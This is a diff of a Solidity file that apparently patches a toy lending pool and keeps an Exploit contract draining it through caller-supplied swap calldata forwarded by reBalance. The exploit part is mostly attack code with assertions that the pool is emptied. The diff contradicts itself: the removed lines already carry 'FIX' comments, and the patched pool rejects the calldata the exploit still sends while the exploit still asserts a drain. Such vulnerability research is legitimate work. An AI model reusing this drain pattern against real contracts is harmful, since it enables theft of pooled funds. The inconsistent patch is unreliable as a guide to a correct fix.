@@ -6,7 +6,7 @@ pragma solidity ^0.8.24;
     Root cause: reBalance forwards caller-supplied _swapData to UniswapIntegration.
     quoteExactInput returns 0, abi.decode accepts that 0, and the tokens already sent
     to the integration stay there. swap() then pulls them to the attacker.
-    Vulnerable line preserved verbatim below (@> VULN). */
+    Patched copy: the changed lines are marked FIX below. */
 
 contract Token {
     string public symbol;
@@ -64,13 +64,14 @@ contract LendingPool {
         address,
         uint256 amount,
         bool,
-        uint256 minAmountOut // FIX: a slippage floor replaces the caller-supplied _swapData
+        bytes calldata _swapData
     ) external {
+        require(_swapData.length == 0, "swap data not accepted"); // FIX: the pool no longer forwards caller calldata to the integration
         weth.transfer(address(uni), amount);
         uint256 balanceBefore = Token(tokenOut).balanceOf(address(this));
         uni.swap(tokenOut, address(this), amount); // FIX: hard-coded swap(); its output is paid to the pool
         decodedOut = Token(tokenOut).balanceOf(address(this)) - balanceBefore; // FIX: count what arrived, not a decoded return word
-        require(decodedOut >= minAmountOut, "slippage");
+        require(decodedOut > 0, "no output"); // FIX: a swap that returns nothing reverts
         tokenIn;
     }
 }
@@ -91,7 +92,7 @@ contract Exploit {
         uint256 supplyAmount = 5 ether;
         weth.mint(address(pool), supplyAmount);
         bytes memory data = abi.encodeWithSelector(uni.quoteExactInput.selector, address(weth), address(weth), 1, address(0));
-        ILendingPoolV0(address(pool)).reBalance(address(weth), address(weth), address(this), supplyAmount, false, data);
+        pool.reBalance(address(weth), address(weth), address(this), supplyAmount, false, data);
         uni.swap(address(weth), address(this), supplyAmount);
         uint256 got = weth.balanceOf(address(this));
         weth.transfer(msg.sender, got);
@@ -101,11 +102,4 @@ contract Exploit {
         require(weth.balanceOf(address(pool)) == 0, "pool still holds weth");
         require(weth.balanceOf(address(uni)) == 0, "integration still holds weth");
     }
-}
-
-// The pre-fix reBalance entry point. The attacker keeps sending the same calldata (same
-// selector and arguments) as in the vulnerable run; the patched LendingPool no longer
-// accepts caller-supplied swap calldata.
-interface ILendingPoolV0 {
-    function reBalance(address, address, address, uint256, bool, bytes calldata) external;
 }
